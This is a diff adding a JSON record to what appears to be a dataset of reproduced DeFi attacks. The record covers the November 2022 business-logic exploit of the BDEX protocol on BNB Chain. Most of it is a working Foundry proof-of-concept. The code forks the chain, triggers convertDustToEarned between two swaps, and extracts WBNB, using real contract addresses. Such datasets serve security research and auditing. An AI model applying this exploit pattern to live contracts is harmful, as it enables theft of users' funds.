@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221105_bdex",
+  "slug": "bdex_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "BDEX",
+  "attack_date": "2022-11-05",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BDEX - Business Logic Flaw - Lost: 16WBNB - Lost: 16WBNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\n\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1588579143830343683\n// TX\n// https://bscscan.com/tx/0xe7b7c974e51d8bca3617f927f86bf907a25991fe654f457991cbf656b190fe94\n\ninterface BvaultsStrategy {\n    function convertDustToEarned() external;\n}\n\ninterface BPair {\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) external;\n    function getReserves() external view returns (uint112 _reserve0, uint112 _reserve1, uint32 _blockTimestampLast);\n}\n\ncontract ContractTest is Test {\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 BDEX = IERC20(0x7E0F01918D92b2750bbb18fcebeEDD5B94ebB867);\n    BvaultsStrategy vaultsStrategy = BvaultsStrategy(0xB2B1DC3204ee8899d6575F419e72B53E370F6B20);\n    BPair Pair = BPair(0x5587ba40B8B1cE090d1a61b293640a7D86Fc4c2D);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        // the ankr rpc maybe dont work , please use QuickNode\n        cheats.createSelectFork(\"bsc\", 22_629_431);\n    }\n\n    function testExploit() public {\n        address(WBNB).call{value: 34 ether}(\"\");\n        uint256 amountin = WBNB.balanceOf(address(this));\n        WBNB.transfer(address(Pair), amountin);\n        (uint256 BDEXReserve, uint256 WBNBReserve,) = Pair.getReserves();\n        uint256 amountout = (998 * amountin * BDEXReserve) / (1000 * WBNBReserve + 998 * amountin);\n        Pair.swap(amountout, 0, address(this), \"\");\n        vaultsStrategy.convertDustToEarned();\n        uint256 amountBDEX = BDEX.balanceOf(address(this));\n        BDEX.transfer(address(Pair), amountBDEX);\n        (uint256 BDEXReserve1, uint256 WBNBReserve1,) = Pair.getReserves();\n        uint256 amountWBNB = (998 * amountBDEX * WBNBReserve1) / (1000 * BDEXReserve1 + 998 * amountBDEX);\n        Pair.swap(0, amountWBNB, address(this), \"\");\n        address(WBNB).call(abi.encodeWithSignature(\"withdraw(uint256)\", 34 * 1e18));\n\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-11/BDEX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "16WBNB"
+  }
+}
